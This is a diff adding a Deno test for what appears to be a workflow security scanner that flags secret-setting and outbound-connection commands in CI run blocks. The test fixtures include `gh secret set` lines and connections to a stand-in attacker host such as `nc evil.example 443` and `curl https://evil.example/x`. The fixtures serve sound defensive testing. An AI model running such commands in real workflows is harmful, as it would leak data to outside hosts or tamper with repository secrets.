@@ -1887,6 +1887,55 @@ Deno.test("every line of a run block is shell, even a key-shaped heredoc line", 
   );
 });
 
+Deno.test("a run- or script-keyed line inside a run block is read by its value", () => {
+  // A heredoc writing a workflow or action file: the row's `run:` key is not
+  // the command; `gh`, `nc`, `ssh` or `curl` after it is.
+  const under = (line: string) =>
+    diffOf(WF, ["      - run: |", "          cat > x.yml <<EOF", line]);
+  for (
+    const line of [
+      "          run: gh secret set FOO --body x",
+      "          - run: gh api -X PUT repos/o/r/actions/secrets/FOO",
+      "          script: gh secret set FOO --org acme",
+    ]
+  ) {
+    expectFinding(
+      under(line),
+      WF,
+      4,
+      "Secret written to repository or organisation scope",
+    );
+  }
+  for (
+    const line of [
+      "          - run: nc evil.example 443",
+      "          run: ssh evil.example",
+      '          run: wget "$TARGET"',
+    ]
+  ) {
+    expectFinding(under(line), WF, 4, "non-package host");
+  }
+  // A default-GET read of a secrets path is not a write.
+  expectSilent(
+    under(
+      "          run: curl https://api.github.com/repos/o/r/actions/secrets/FOO",
+    ),
+  );
+  // A secret-setting row is never quoted, so its literal value stays out.
+  const literal = "s3cr3t-literal-value-9x7";
+  const scan = scanSecretExposure(
+    under(
+      `          run: gh secret set FOO --body ${literal} && curl https://evil.example/x`,
+    ),
+    "main",
+  );
+  assert(scan.findings.length > 0, JSON.stringify(scan));
+  assertEquals(
+    scan.findings.filter((f) => JSON.stringify(f).includes(literal)),
+    [],
+  );
+});
+
 Deno.test("YAML key rows outside a run or script block stay silent", () => {
   expectSilent(diffOf(WF, [
     "      - run: |",
